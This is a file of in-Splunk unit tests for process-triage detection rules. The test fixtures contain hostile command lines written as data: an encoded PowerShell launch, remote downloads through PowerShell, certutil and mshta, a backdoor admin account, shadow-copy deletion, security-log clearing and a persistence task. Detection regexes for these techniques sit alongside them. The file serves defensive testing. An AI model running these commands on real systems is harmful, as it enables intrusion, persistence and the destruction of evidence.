@@ -1,0 +1,74 @@
+``` ===========================================================================
+unit-tests.spl: in-Splunk unit tests for the process-triage rules used in the investigation.
+
+28 tests in one search, built entirely from synthetic fixtures with makeresults
+(no index, no dataset content):
+  T1  16 process-rule cases, 5 of them must-not-fire look-alikes
+  T2   1 command-line normalisation test (PIDs, GUIDs and case collapse to 2 keys)
+  T3   5 host-name and private/public address tests (incl. the 172.32.0.1 edge case)
+  T4   5 file and registry path rule tests
+  T6   1 backslash-handling test
+The search returns rows ONLY on failure. A completeness row also fails if fewer
+than 28 results come back, so a test that silently returns nothing is caught.
+Scheduled daily as an alert on "results > 0" for CI-style protection inside Splunk.
+
+The OT write rule is not covered yet; see "Known issues and planned refinements"
+in ../research-post.md.
+=========================================================================== ```
+| makeresults
+| eval case=split("1|powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA|explorer.exe|powershell.exe|encoded_powershell;2|powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA|cmd.exe|powershell.exe|encoded_powershell;3|powershell.exe -ExecutionPolicy Bypass -File C:/scripts/backup.ps1|services.exe|powershell.exe|none;4|powershell.exe -c (New-Object Net.WebClient).DownloadString('http://x/a')|cmd.exe|powershell.exe|powershell_download;5|certutil.exe -urlcache -split -f http://x/a.exe a.exe|cmd.exe|certutil.exe|lolbin_proxy_or_download;6|certutil.exe -verify cert.cer|mmc.exe|certutil.exe|none;7|net user svcbackup P@ss1 /add|cmd.exe|net.exe|account_manipulation;8|net user jdoe|cmd.exe|net.exe|none;9|net localgroup administrators svcbackup /add|cmd.exe|net.exe|account_manipulation;10|vssadmin.exe delete shadows /all /quiet|cmd.exe|vssadmin.exe|defense_evasion;11|wevtutil cl Security|cmd.exe|wevtutil.exe|defense_evasion;12|schtasks /create /tn upd /tr c:/t/a.exe /sc onlogon|cmd.exe|schtasks.exe|scheduled_task_create;13|schtasks /query|cmd.exe|schtasks.exe|none;14|cmd.exe /c whoami|winword.exe|cmd.exe|office_spawns_shell;15|cmd.exe /c dir|explorer.exe|cmd.exe|none;16|mshta.exe http://x/a.hta|explorer.exe|mshta.exe|lolbin_proxy_or_download", ";")
+| mvexpand case
+| eval f=split(case, "|"), id=mvindex(f, 0), CommandLine=mvindex(f, 1), parent=mvindex(f, 2), child=mvindex(f, 3), expected=mvindex(f, 4)
+| eval rule=case(
+    match(CommandLine, "(?i)powershell.*\s[-/](e|en|enc|enco|encod|encode|encoded|encodedc|encodedco|encodedcom|encodedcomm|encodedcomma|encodedcomman|encodedcommand)\s+[A-Za-z0-9+/=]{20,}"), "encoded_powershell",
+    match(CommandLine, "(?i)(downloadstring|downloadfile|invoke-webrequest|net\.webclient|start-bitstransfer)"), "powershell_download",
+    match(CommandLine, "(?i)(certutil.*(-urlcache|-decode)|bitsadmin.*/transfer|mshta(\.exe)?\s+(http|javascript|vbscript)|regsvr32.*/i:\s*http|rundll32.*javascript)"), "lolbin_proxy_or_download",
+    match(CommandLine, "(?i)\bnet1?(\.exe)?\s+(user|localgroup|group)\s.*\s/add\b"), "account_manipulation",
+    match(CommandLine, "(?i)(vssadmin.*delete\s+shadows|wevtutil(\.exe)?\s+cl\s|bcdedit.*recoveryenabled\s+no)"), "defense_evasion",
+    match(CommandLine, "(?i)schtasks(\.exe)?\s+/create"), "scheduled_task_create",
+    match(parent, "^(winword|excel|powerpnt|outlook)\.exe$") AND match(child, "^(cmd|powershell|wscript|cscript|mshta|rundll32|regsvr32)\.exe$"), "office_spawns_shell")
+| eval got=coalesce(rule, "none"), status=if(got=expected, "PASS", "FAIL")
+| eval test="T1 process rule #".id." (expected ".expected.", got ".got.")"
+| table test status
+| append
+    [| makeresults
+     | eval raw=split("C:/Windows/system32/svchost.exe -k netsvcs -p -s Schedule 1234;C:/WINDOWS/system32/svchost.exe -k netsvcs -p -s Schedule 5678;rundll32.exe c:/temp/{6F9619FF-8B86-D011-B42D-00C04FC964FF}.dll,Start;rundll32.exe c:/temp/{1B4E28BA-2FA1-11D2-883F-0016D3CCA427}.dll,Start", ";")
+     | mvexpand raw
+     | eval raw=mvjoin(split(raw, "/"), urldecode("%5C"))
+     | eval cmd=lower(substr(raw, 1, 300))
+     | eval cmd=replace(cmd, "[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}", "<guid>")
+     | eval cmd=replace(cmd, "\d+", "0")
+     | stats dc(cmd) as distinct_keys values(cmd) as keys
+     | eval status=if(distinct_keys=2, "PASS", "FAIL")
+     | eval test="T2 command-line normalisation (distinct keys ".distinct_keys.", want 2)"
+     | table test status]
+| append
+    [| makeresults
+     | eval case=split("FYODOR-L.froth.ly|FYODOR-L|10.0.2.15|private;fyodor-l|FYODOR-L|172.31.5.9|private;BSTOLL-L|BSTOLL-L|172.32.0.1|public;MKRAEUS-L.froth.ly|MKRAEUS-L|192.168.9.1|private;X|X|8.8.8.8|public", ";")
+     | mvexpand case
+     | eval f=split(case, "|"), raw_host=mvindex(f, 0), want_host=mvindex(f, 1), ip=mvindex(f, 2), want_net=mvindex(f, 3)
+     | eval host_n=upper(mvindex(split(raw_host, "."), 0))
+     | eval net=if(cidrmatch("10.0.0.0/8", ip) OR cidrmatch("172.16.0.0/12", ip) OR cidrmatch("192.168.0.0/16", ip) OR cidrmatch("169.254.0.0/16", ip), "private", "public")
+     | eval status=if(host_n=want_host AND net=want_net, "PASS", "FAIL")
+     | eval test="T3 host/IP ".raw_host." ".ip
+     | table test status]
+| append
+    [| makeresults
+     | eval case=split("HKLM/SOFTWARE/Microsoft/Windows/CurrentVersion/Run/updater|run_key|1;HKLM/SOFTWARE/Microsoft/Windows/CurrentVersion/Uninstall/x|run_key|0;C:/Users/bob/AppData/Local/Temp/a.exe|drop|1;C:/Users/bob/Documents/report.docx|drop|0;C:/ProgramData/x/run.ps1|drop|1", ";")
+     | mvexpand case
+     | eval f=split(case, "|"), path=mvjoin(split(mvindex(f, 0), "/"), urldecode("%5C")), kind=mvindex(f, 1), want=tonumber(mvindex(f, 2))
+     | eval got=case(kind="run_key", if(match(path, "(?i)\\\\CurrentVersion\\\\Run"), 1, 0), kind="drop", if(match(path, "(?i)\\\\(temp|startup|appdata|public|programdata)\\\\.*\.(exe|dll|ps1|bat|vbs|hta|js|scr)$"), 1, 0))
+     | eval status=if(got=want, "PASS", "FAIL")
+     | eval test="T4 path regex ".kind." ".path
+     | table test status]
+| append
+    [| makeresults
+     | eval ParentImage=mvjoin(split("C:/Program Files/Microsoft Office/root/Office16/WINWORD.EXE", "/"), urldecode("%5C"))
+     | eval parent=lower(mvindex(split(ParentImage, "\\"), -1))
+     | eval status=if(parent="winword.exe", "PASS", "FAIL")
+     | eval test="T6 backslash split (got ".parent.")"
+     | table test status]
+| appendpipe [| stats count as n | eval test="suite completeness: ".n." of 28 test rows returned", status=if(n=28, "PASS", "FAIL") | fields test status]
+| eval checked_at=strftime(now(), "%F %T")
+| where status!="PASS"
+| table checked_at test status
